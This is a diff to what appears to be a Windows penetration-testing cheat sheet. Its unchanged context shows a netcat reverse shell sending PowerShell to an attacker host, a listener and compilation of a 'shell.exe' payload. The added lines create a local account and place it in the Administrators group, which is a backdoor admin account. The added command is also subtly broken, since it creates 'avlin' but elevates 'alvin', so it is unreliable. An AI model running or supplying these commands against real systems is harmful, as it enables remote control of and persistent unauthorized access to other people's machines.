@@ -38,11 +38,13 @@ nc.exe kali port -e powershell
 rlwrap nc -nvlp 4242
 ```
 
-### Listing Users
-##### list all
+### Users
+##### list all users
 `net users`
 ##### get details
 `net user bob`
+##### add a user to Administrators group
+`net user avlin passw0rd! /add ; net localgroup administrators alvin /add`
 
 ### Compile c/c++
 `x86_64-w64-mingw32-gcc -o shell.exe ProgramName.c`
